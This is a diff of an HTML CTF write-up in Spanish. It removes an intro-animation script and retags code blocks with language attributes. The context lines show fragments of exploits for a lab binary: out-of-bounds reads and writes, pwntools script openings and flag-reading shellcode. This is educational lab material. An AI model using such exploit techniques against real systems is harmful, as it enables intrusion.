@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -287,7 +286,7 @@ OK</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya que tenemos el código fuente en <code class="language-plaintext highlighter-rouge">C</code> podemos analizarlo directamente y no es necesario desensamblar el binario, iniciamos por la función <code class="language-plaintext highlighter-rouge">main</code> la cual se encarga de inicializar varios procesos y luego ejecuta de forma asincrónica varias funciones.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">int</span><span class="na"> main</span><span class="p">() {
     init_buffers();
     init_flagprocess();
@@ -309,7 +308,7 @@ OK</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La primera función interesante es <code class="language-plaintext highlighter-rouge">init_handlers</code>, esta se encarga de llenar el arreglo <code class="language-plaintext highlighter-rouge">handlers</code> con una función del checker, hasta llenar las <code class="language-plaintext highlighter-rouge">1160</code> posiciones del arreglo.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> NUM_CHECK_FUNCS </span><span class="mi">290</span><span class="o"> *</span><span class="mi"> 4</span><span class="p">
 
 CheckFunc handlers[NUM_CHECK_FUNCS];
@@ -327,7 +326,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">service_checker</code> que se ejecuta elige de forma aleatoria la variable <code class="language-plaintext highlighter-rouge">op</code> entre las <code class="language-plaintext highlighter-rouge">1160</code> opciones posibles, luego llama a <code class="language-plaintext highlighter-rouge">execute_check</code> y espera un máximo de <code class="language-plaintext highlighter-rouge">100ms</code>, si el resultado es <code class="language-plaintext highlighter-rouge">True</code> simplemente devuelve <code class="language-plaintext highlighter-rouge">OK</code>, si es <code class="language-plaintext highlighter-rouge">False</code> devuelve que algo no anda bien pero si pasa el <code class="language-plaintext highlighter-rouge">timeout</code> directamente cierra el programa.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> NUM_CHECK_FUNCS </span><span class="mi">290</span><span class="o"> *</span><span class="mi"> 4
 </span><span class="o">#define</span><span class="na"> TIMEOUT_CHECK_FUNC </span><span class="mi">100
 
@@ -364,7 +363,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">execute_check</code> toma el parámetro <code class="language-plaintext highlighter-rouge">op</code> elegido aleatoriamente para entrar en uno de los casos del <code class="language-plaintext highlighter-rouge">switch</code>, cada uno de los casos llama a un <code class="language-plaintext highlighter-rouge">check</code> que toma como argumento el valor del arreglo <code class="language-plaintext highlighter-rouge">handlers</code> en la posición que indica el caso.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">bool</span><span class="na"> execute_check</span><span class="p">(</span><span class="no">int</span><span class="ra"> op</span><span class="p">) {
     std::cout</span><span class="o"> <<</span><span class="s"> "Checking... "</span><span class="o"> <<</span><span class="p"> op</span><span class="o"> <<</span><span class="p"> std::endl;
 
@@ -387,7 +386,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">Cada una de las funciones <code class="language-plaintext highlighter-rouge">check</code> toman como parámetro la función que se tomó del array y definen <code class="language-plaintext highlighter-rouge">5</code> argumentos de la <code class="language-plaintext highlighter-rouge">a</code> a la <code class="language-plaintext highlighter-rouge">e</code> asignándoles a cada uno un número entero diferentes para cada caso, luego de llamar a la función verifican que algunas variables tengan otros valores que define cada función y son diferentes a los originales, si no es así indicaría que no se llamó a la función y el programa se alteró.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> TIMEOUT_CHECK_FUNC </span><span class="mi">160</span><span class="p">
 
 </span><span class="no">bool</span><span class="na"> check_000</span><span class="p">(CheckFunc</span><span class="ra"> check</span><span class="p">) {
@@ -422,7 +421,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">Las funciones <code class="language-plaintext highlighter-rouge">fn</code> realmente son múy simples, toman cada uno de sus parámetros y modifican el valor de todas las variables, esto para la validación que vimos se hace en los <code class="language-plaintext highlighter-rouge">checks</code>, si se llama a cualquier otra función en el check los valores no coincidirán.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> fn_000</span><span class="p">(</span><span class="no">int</span><span class="o"> *</span><span class="ra">a</span><span class="p">,</span><span class="no"> int</span><span class="o"> *</span><span class="ra">b</span><span class="p">,</span><span class="no"> int </span><span class="o">*</span><span class="ra">c</span><span class="p">,</span><span class="no"> int</span><span class="o"> *</span><span class="ra">d</span><span class="p">,</span><span class="no"> int</span><span class="o"> *</span><span class="ra">e</span><span class="p">) {
     </span><span class="o">*</span><span class="p">b</span><span class="o"> =</span><span class="mi"> 152045996</span><span class="p">;
     </span><span class="o">*</span><span class="p">c</span><span class="o"> =</span><span class="mi"> 727562417</span><span class="p">;
@@ -447,7 +446,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 <br><h3 class="post-title">Flag 0</h3><br>
 
 <p class="plain-text">Una vez entendimos el funcionamiento del <code class="language-plaintext highlighter-rouge">checker</code> analizaremos <code class="language-plaintext highlighter-rouge">main_menu</code>, este ejecuta un <code class="language-plaintext highlighter-rouge">switch</code> que llama a una función u otra dependiendo la opción elegida.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> main_menu</span><span class="p">() {
     </span><span class="no">bool</span><span class="p"> op_leer</span><span class="o"> =</span><span class="mi"> true</span><span class="p">;
     </span><span class="no">bool</span><span class="p"> op_reporte</span><span class="o"> =</span><span class="mi"> true</span><span class="p">;
@@ -500,7 +499,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">Si elegimos la opción <code class="language-plaintext highlighter-rouge">1</code> se ejecuta la función <code class="language-plaintext highlighter-rouge">registrar_tarjeta</code>, esta agrega la tarjeta que introducimos al arreglo <code class="language-plaintext highlighter-rouge">tarjetas</code> el cual tiene un máximo de <code class="language-plaintext highlighter-rouge">0x100</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="p">std::string tarjetas[</span><span class="mi">0x100</span><span class="p">];
 </span><span class="no">int</span><span class="p"> cnt_tarjetas </span><span class="o">=</span><span class="mi"> 0</span><span class="p">;
 
@@ -523,7 +522,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">Pasamos al caso <code class="language-plaintext highlighter-rouge">2</code> que llama a <code class="language-plaintext highlighter-rouge">registrar_NIP</code> la cual se encarga de escribir un nip en una posición del array <code class="language-plaintext highlighter-rouge">nip_cifrado</code> que el usuario controla, encontramos la vulnerabilidad y es un <code class="language-plaintext highlighter-rouge">Out-Of-Bounds</code> que ocurre cuando ingresamos una posición fuera del arreglo, esto escribiría el <code class="language-plaintext highlighter-rouge">nip</code> introducido en otra parte de la memoria.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="na">uint64_t </span><span class="p">nip_cifrado[</span><span class="mi">0x100</span><span class="p">];
 
 </span><span class="no">void</span><span class="na"> registrar_NIP</span><span class="p">() {
@@ -550,7 +549,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">En la opción <code class="language-plaintext highlighter-rouge">3</code> llama a <code class="language-plaintext highlighter-rouge">consultar_NIP</code>, existe la misma vulnerabilidad <code class="language-plaintext highlighter-rouge">Out-Of-Bounds</code> pero esta vez bajo una primitiva de lectura ya que la función se encarga de leer un secreto del arreglo <code class="language-plaintext highlighter-rouge">nip_cifrado</code>, sin embargo es necesario pasar una validación de autenticación como <code class="language-plaintext highlighter-rouge">admin</code>, pero las podemos ver en el código, así que es fácil.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> consultar_NIP</span><span class="p">() {
     </span><span class="no">puts</span><span class="p">(</span><span class="s">"Admin requerido."</span><span class="p">);
     std::cout</span><span class="o"> <<</span><span class="s"> "User: "</span><span class="p">;
@@ -570,7 +569,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">init_flags</code> se encarga de almacenar en la variable global <code class="language-plaintext highlighter-rouge">flag_00</code> el contenido del archivo <code class="language-plaintext highlighter-rouge">flag_00.txt</code> que es por donde iniciaremos la explotación.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">char</span><span class="p"> flag_00[</span><span class="mi">0x30</span><span class="p">];
 
 </span><span class="no">void</span><span class="na"> init_flags</span><span class="p">() {
@@ -591,7 +590,7 @@ CheckFunc handlers[NUM_CHECK_FUNCS];
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciamos automatizando este proceso, lo primero es usar la opción <code class="language-plaintext highlighter-rouge">3</code> que permite la lectura del arreglo <code class="language-plaintext highlighter-rouge">nip_cifrado</code>, pero requiere enviar la contraseña de <code class="language-plaintext highlighter-rouge">admin</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process
 
@@ -631,7 +630,7 @@ b'hackdef{'
 </code></pre></div></div><br>
 
 <p class="plain-text">Así que la idea es simple, leer de <code class="language-plaintext highlighter-rouge">8</code> en <code class="language-plaintext highlighter-rouge">8</code> bytes subiendo la posición hasta que la cadena contenga el caracter <code class="language-plaintext highlighter-rouge">}</code> lo que significaría el final de la flag, al ejecutar el exploit podemos ver el contenido la primera <code class="language-plaintext highlighter-rouge">flag</code> que obtuvimos con el <code class="language-plaintext highlighter-rouge">OOB</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, p64, log
 
@@ -667,7 +666,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 <br><h3 class="post-title">Flag 1</h3><br>
 
 <p class="plain-text"></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">char</span><span class="na"> check_flag01</span><span class="p">[</span><span class="mi">0x10</span><span class="p">];
 
 </span><span class="no">void</span><span class="na"> init_flags</span><span class="p">() {
@@ -698,7 +697,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb
 
@@ -734,7 +733,7 @@ Servicio interno de tarjetas de credito
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, log
 
@@ -763,7 +762,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 <section class="post" id="flag2">
 <br><h3 class="post-title">Flag 2</h3><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="p">CheckFunc addr_fn000</span><span class="o"> =</span><span class="mi"> 0</span><span class="p">;
 
 </span><span class="no">void</span><span class="na"> service_flag_checker</span><span class="p">() {
@@ -798,7 +797,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb, p64
 
@@ -831,7 +830,7 @@ shell.interactive()</span>
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, p64, log
 
@@ -869,7 +868,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 <section class="post" id="flag3">
 <br><h3 class="post-title">Flag 3</h3><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> service_flag_checker</span><span class="p">() {
     std::this_thread::sleep_for(std::chrono::seconds(</span><span class="mi">5</span><span class="p">));
 
@@ -893,7 +892,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb
 
@@ -915,7 +914,7 @@ shell.interactive()</span>
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, log
 
@@ -944,7 +943,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 <section class="post" id="flag4">
 <br><h3 class="post-title">Flag 4</h3><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">case</span><span class="mi"> 0x52e6</span><span class="p">:
     </span><span class="o">if</span><span class="p"> (op_reporte) {
         op_reporte </span><span class="o">=</span><span class="mi"> false</span><span class="p">;
@@ -955,7 +954,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
     </span><span class="o">break</span><span class="p">;</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define </span><span class="na">TAM_SHELLCODE</span><span class="mi"> 0x1000
 
 </span><span class="no">void</span><span class="na"> info_reporte</span><span class="p">() {
@@ -985,7 +984,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, log
 
@@ -1012,7 +1011,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag: </span><span cla
 <section class="post" id="flag5">
 <br><h3 class="post-title">Flag 5</h3><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define </span><span class="na">TAM_SHELLCODE</span><span class="mi"> 0x1000
 
 </span><span class="no">void</span><span class="na"> info_reporte</span><span class="p">() {
@@ -1042,7 +1041,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag: </span><span cla
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb, asm
 
@@ -1103,7 +1102,7 @@ LEGEND: </span><span class="am">STACK</span><span class="p"> |</span><span class
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb, asm, p64
 
@@ -1171,7 +1170,7 @@ Continuing.
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> init_seccomp</span><span class="p">() {
     scmp_filter_ctx ctx</span><span class="o"> =</span><span class="p"> seccomp_init(SCMP_ACT_ALLOW);
 
@@ -1208,7 +1207,7 @@ Continuing.
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include</span><span class="s"> &ltunistd.h>
 </span><span class="o">#include</span><span class="s"> &ltfcntl.h>
 
@@ -1222,7 +1221,7 @@ Continuing.
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode </span><span class="o">= </span><span class="p">asm(</span><span class="s">"""
     int3                        # breakpoint
 
@@ -1276,7 +1275,7 @@ Continuing.
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, asm, p64, log
 
@@ -1336,7 +1335,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 <section class="post" id="flag6">
 <br><h3 class="post-title">Flag 6</h3><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> init_flagprocess</span><span class="p">() {
     </span><span class="no">int</span><span class="p"> p2c[</span><span class="mi">2</span><span class="p">];
     </span><span class="no">int</span><span class="p"> c2p[</span><span class="mi">2</span><span class="p">];
@@ -1398,7 +1397,7 @@ Breakpoint 1,</span><span class="az"> 0x0000555555593e88</span><span class="p"> 
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">int</span><span class="na"> main</span><span class="p">(</span><span class="no">int</span><span class="ra"> argc</span><span class="p">,</span><span class="no"> char</span><span class="o"> *</span><span class="ra">argv</span><span class="p">[]) {
     init_buffers();
     imprimir_flag06();
@@ -1445,7 +1444,7 @@ Breakpoint 1,</span><span class="az"> 0x0000555555593e88</span><span class="p"> 
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">void</span><span class="na"> imprimir_flag06</span><span class="p">() {
     std::ifstream archivo(</span><span class="s">"/root/flag_06.txt"</span><span class="p">);
     </span><span class="o">if</span><span class="p"> (</span><span class="o">!</span><span class="p">archivo.is_open()) {
@@ -1466,7 +1465,7 @@ Breakpoint 1,</span><span class="az"> 0x0000555555593e88</span><span class="p"> 
 hackdef{6_f4k3_fl4g_4_t35t1ng}</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode</span><span class="o"> =</span><span class="p"> asm(</span><span class="s">"""
     xor rax, rax # $rax = read()
     push 0x5     # /print_flag stdout
@@ -1483,7 +1482,7 @@ hackdef{6_f4k3_fl4g_4_t35t1ng}</span>
 """</span><span class="p">,</span><span class="ra"> arch</span><span class="o">=</span><span class="s">"amd64"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, asm, p64, log
 
@@ -1534,7 +1533,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 <section class="post" id="flag7">
 <br><h3 class="post-title">Flag 7</h3><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="p">UUID</span><span class="na"> get_random_uuid</span><span class="p">() {
     std::ifstream urandom(</span><span class="s">"/dev/urandom"</span><span class="p">, std::ios::in</span><span class="o"> |</span><span class="p"> std::ios::binary);
     </span><span class="o">if</span><span class="p"> (</span><span class="o">!</span><span class="p">urandom) {
@@ -1551,7 +1550,7 @@ log.info(</span><span class="no">f</span><span class="s">"Flag:</span><span clas
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> ITERACIONES</span><span class="mi"> 0x1300000
 
 </span><span class="p">SHA256_DIGEST</span><span class="na"> sha256</span><span class="p">(</span><span class="o">const</span><span class="no"> unsigned char</span><span class="o"> *</span><span class="ra">content</span><span class="p">,</span><span class="na"> size_t </span><span class="ra">len</span><span class="p">) {
@@ -1575,7 +1574,7 @@ SHA256_DIGEST </span><span class="na">sha256_powN</span><span class="p">(</span>
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">def</span><span class="na"> sha256</span><span class="p">(</span><span class="ra">nonce</span><span class="p">):
     hash</span><span class="o"> =</span><span class="na"> bytes</span><span class="p">.fromhex(nonce.decode())
     </span><span class="o">for</span><span class="p"> i</span><span class="o"> in</span><span class="no"> range</span><span class="p">(</span><span class="mi">0x1300000</span><span class="p">):
@@ -1614,7 +1613,7 @@ mylpwn
 hackdef{mylpwn_f4k3_fl4g_4_t35t1ng}</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include </span><span class="s">&ltunistd.h>
 
 </span><span class="no">int</span><span class="na"> main</span><span class="p">() {
@@ -1635,7 +1634,7 @@ hackdef{mylpwn_f4k3_fl4g_4_t35t1ng}</span>
 </span><span class="p">}</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode</span><span class="o"> =</span><span class="p"> asm(</span><span class="s">"""
     push 0x5                 # /print_flag stdout
     pop rdi                  # $rdi = fd
@@ -1697,7 +1696,7 @@ hackdef{mylpwn_f4k3_fl4g_4_t35t1ng}</span>
 """</span><span class="p">, </span><span class="ra">arch</span><span class="o">=</span><span class="s">"amd64"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">nonce</span><span class="o"> =</span><span class="p"> shell.recv(</span><span class="mi">32</span><span class="p">)
 log.info(</span><span class="no">f</span><span class="s">"Nonce:</span><span class="p"> {nonce.decode()}</span><span class="s">"</span><span class="p">)
 
@@ -1713,7 +1712,7 @@ log.info(</span><span class="no">f</span><span class="s">"Answer:</span><span cl
 shell.sendline(answer.encode())</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, asm, p64, log, hashlib
 
@@ -1838,7 +1837,7 @@ Te descubri hacker!
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cpp"><div class="highlight"><pre class="highlight">
 <code><span class="no">bool</span><span class="p"> op_leer</span><span class="o"> =</span><span class="mi"> true</span><span class="p">;
 
 </span><span class="o">case</span><span class="mi"> 3</span><span class="p">:
@@ -1888,7 +1887,7 @@ LEGEND:</span><span class="am"> STACK</span><span class="p"> | </span><span clas
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb
 
@@ -1937,7 +1936,7 @@ LEGEND:</span><span class="am"> STACK</span><span class="p"> |</span><span class
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb, log
 
@@ -1981,7 +1980,7 @@ LEGEND:</span><span class="am"> STACK</span><span class="p"> |</span><span class
